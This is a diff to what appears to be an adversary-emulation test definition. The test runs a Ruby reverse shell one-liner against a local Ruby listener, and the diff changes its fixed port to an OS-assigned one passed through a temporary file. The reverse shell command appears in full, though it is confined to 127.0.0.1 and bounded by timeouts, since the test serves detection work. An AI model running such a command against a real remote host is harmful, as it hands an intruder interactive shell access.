@@ -303,13 +303,10 @@ atomic_tests:
     Starts a short-lived listener on the loopback interface with Ruby, then connects back to it with the classic Ruby reverse shell one-liner
     ("ruby -rsocket -e 'c=TCPSocket.open(...);exec "/bin/sh","-i",:in=>c,:out=>c,:err=>c'"). The listener sends the command "id" followed by "exit" to
     the shell and prints the output, then everything terminates by itself. All traffic stays on 127.0.0.1.
+    The listener binds an OS-assigned ephemeral port (port 0) and passes it to the client through a private temporary file, so no fixed port can be
+    claimed by another local process before the shell connects.
   supported_platforms:
   - linux
-  input_arguments:
-    listen_port:
-      description: Local TCP port used by the listener and the reverse shell
-      type: integer
-      default: 4444
   dependency_executor_name: sh
   dependencies:
   - description: |
@@ -322,10 +319,12 @@ atomic_tests:
     name: sh
     elevation_required: false
     command: |
-      timeout 15 ruby -rsocket -e 's=TCPServer.new("127.0.0.1",#{listen_port});c=s.accept;c.puts "id";c.puts "exit";puts c.read' &
+      portfile="$(mktemp)"
+      timeout 15 ruby -rsocket -e 's=TCPServer.new("127.0.0.1",0);File.write(ARGV[0],s.addr[1].to_s);c=s.accept;c.puts "id";c.puts "exit";puts c.read' "$portfile" &
       sleep 2
-      timeout 10 ruby -rsocket -e 'c=TCPSocket.open("127.0.0.1",#{listen_port});exec "/bin/sh","-i",:in=>c,:out=>c,:err=>c'
+      timeout 10 ruby -rsocket -e 'c=TCPSocket.open("127.0.0.1",File.read(ARGV[0]).to_i);exec "/bin/sh","-i",:in=>c,:out=>c,:err=>c' "$portfile"
       wait
+      rm -f "$portfile"
     cleanup_command: |
-      # The listener and the shell end by themselves (bounded by timeout): nothing was written to disk
+      # The listener and the shell end by themselves (bounded by timeout) and the port file is removed by the command
       true
